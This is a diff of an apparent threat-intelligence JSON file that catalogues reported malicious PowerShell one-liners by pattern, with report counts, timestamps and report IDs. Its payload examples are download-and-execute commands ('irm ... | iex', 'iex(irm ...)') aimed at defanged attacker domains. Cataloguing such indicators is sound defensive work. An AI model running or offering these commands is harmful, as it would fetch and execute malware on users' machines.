@@ -900,21 +900,6 @@
     ]
   },
   {
-    "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 2,
-    "ReportCount": 2,
-    "FirstSeen": "2026-12-08T17:53:51.402000+00:00",
-    "LastSeen": "2026-12-08T18:06:29.509000+00:00",
-    "ReportIds": [
-      "cmxf00957000e0omlyp4e670t",
-      "cmxf0gi2k00550omlgnmi6nag"
-    ],
-    "PayloadExamples": [
-      "irm 'https://prediyama[.]icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4' | iex;",
-      "irm 'https://prediyama[.]icu/sxpgS5ma5WZaT2to=7d201144409837af' | iex;"
-    ]
-  },
-  {
     "Pattern": "iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 20,
@@ -996,6 +981,21 @@
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
+    ]
+  },
+  {
+    "Pattern": "iex(irm <URL>)",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 3,
+    "FirstSeen": "2026-12-15T17:26:23.546000+00:00",
+    "LastSeen": "2026-12-15T17:52:43.053000+00:00",
+    "ReportIds": [
+      "cmxoz3w8h17lr0oml1f19bx0w",
+      "cmxp01qrh17mp0oml68xntb5u",
+      "cmxp01r5j17mq0omlx77ikgzl"
+    ],
+    "PayloadExamples": [
+      "iex(irm nersdeoyioyrpr[.]com/h)"
     ]
   },
   {
@@ -1468,16 +1468,16 @@
     ]
   },
   {
-    "Pattern": "iex(irm <URL>)",
+    "Pattern": "irm '<URL>' | iex;",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
-    "FirstSeen": "2026-12-15T17:26:23.546000+00:00",
-    "LastSeen": "2026-12-15T17:26:23.546000+00:00",
+    "FirstSeen": "2026-12-08T18:06:29.509000+00:00",
+    "LastSeen": "2026-12-08T18:06:29.509000+00:00",
     "ReportIds": [
-      "cmxoz3w8h17lr0oml1f19bx0w"
+      "cmxf0gi2k00550omlgnmi6nag"
     ],
     "PayloadExamples": [
-      "iex(irm nersdeoyioyrpr[.]com/h)"
+      "irm 'https://prediyama[.]icu/sxpgS5ma5WZaT2to=7d201144409837af' | iex;"
     ]
   },
   {
